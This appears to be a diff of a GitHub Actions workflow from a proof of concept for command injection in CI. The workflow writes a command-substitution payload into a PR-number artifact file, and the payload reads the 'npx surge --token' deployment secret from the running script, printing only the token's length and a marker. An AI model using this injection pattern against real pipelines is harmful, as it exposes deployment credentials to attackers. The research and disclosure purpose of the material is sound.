@@ -11,7 +11,7 @@ jobs:
           mkdir -p assets
           echo poc > assets/index.html
           cat > pr-id.txt <<'EOF'
-          x$(echo POC-SHELL-EXEC >&2; sed -n 's/.*--token \([^ ]*\).*/\1/p' "$0" | wc -c >&2; true)/
+          x$(echo POC-SHELL-EXEC >&2; sed -n '/npx surge/s/.*--token \([^ ]*\).*/\1/p' "$0" | wc -c >&2; true)/
           EOF
           cat pr-id.txt
       - name: Upload PR number
